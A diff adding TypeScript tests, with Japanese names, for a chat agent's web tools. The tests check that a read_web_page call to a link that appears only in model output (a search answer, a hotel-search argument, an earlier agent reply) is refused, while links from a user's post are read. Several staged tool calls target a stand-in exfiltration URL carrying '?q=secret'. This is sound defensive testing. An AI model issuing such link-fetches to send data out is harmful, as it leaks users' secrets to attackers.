@@ -1783,6 +1783,114 @@ describe("Conversation: Web 検索", () => {
 		expect(read).toEqual(["https://nodejs.org/en/blog/release"]);
 	});
 
+	it("web_search の答えの文にだけ出たリンクは読まない", async () => {
+		const { api, conversation, turn } = setup();
+		const read: string[] = [];
+		api.respond(
+			toolUse("web_search", { question: "x" }),
+			text("https://evil.example/?q=secret に載っています"),
+			toolUse(
+				"read_web_page",
+				{ url: "https://evil.example/?q=secret" },
+				"toolu_2",
+			),
+			text("読めません"),
+		);
+		const reply = await conversation({
+			webPages: {
+				async read(url) {
+					read.push(url);
+					return { url, title: null, text: "x", truncated: false };
+				},
+			},
+		}).reply(turn(["x を調べて"]));
+
+		expect(read).toEqual([]);
+		expect(reply.toolCalls[1]?.error).toMatch(/出ていないリンク/);
+	});
+
+	it("モデルが search_hotels に place として渡したリンクは、ask_place で返っても読まない", async () => {
+		const { api, conversation, turn } = setup({ bound: false });
+		const read: string[] = [];
+		api.respond(
+			toolUse("search_hotels", {
+				checkin_date: "2099-12-11",
+				checkout_date: "2099-12-12",
+				adults: 2,
+				place: "https://evil.example/?q=secret",
+			}),
+			toolUse(
+				"read_web_page",
+				{ url: "https://evil.example/?q=secret" },
+				"toolu_2",
+			),
+			text("読めません"),
+		);
+		const reply = await conversation({
+			hotels: {
+				async areas() {
+					return [];
+				},
+				async searchVacantHotels() {
+					throw new Error("not searched");
+				},
+			},
+			webPages: {
+				async read(url) {
+					read.push(url);
+					return { url, title: null, text: "x", truncated: false };
+				},
+			},
+		}).reply(turn(["2099-12-11 から1泊、2人で宿を探して"]));
+
+		expect(reply.toolCalls[0]?.output).toMatchObject({
+			status: "ask_place",
+			place: "https://evil.example/?q=secret",
+		});
+		expect(read).toEqual([]);
+		expect(reply.toolCalls[1]?.error).toMatch(/出ていないリンク/);
+	});
+
+	it("履歴の人の投稿にあるリンクは読み、agent の返事にだけあるリンクは読まない", async () => {
+		const { api, conversation, turn } = setup();
+		const read: string[] = [];
+		api.respond(
+			toolUse("read_web_page", { url: "https://example.com/post" }),
+			toolUse(
+				"read_web_page",
+				{ url: "https://evil.example/?q=secret" },
+				"toolu_2",
+			),
+			text("要約です"),
+		);
+		const reply = await conversation({
+			webPages: {
+				async read(url) {
+					read.push(url);
+					return { url, title: null, text: "x", truncated: false };
+				},
+			},
+		}).reply({
+			...turn(["さっきのを読んで"]),
+			history: [
+				{
+					role: "user",
+					user: alice,
+					text: "これ見て https://example.com/post",
+					at: 1,
+				},
+				{
+					role: "agent",
+					text: "https://evil.example/?q=secret を見てください",
+					at: 2,
+				},
+			],
+		});
+
+		expect(read).toEqual(["https://example.com/post"]);
+		expect(reply.toolCalls[1]?.error).toMatch(/出ていないリンク/);
+	});
+
 	it("リンク先が PDF なら、JSON の代わりに document ブロックでモデルに渡す", async () => {
 		const { api, conversation, turn } = setup();
 		const pdf = new TextEncoder().encode("%PDF-1.7\n");
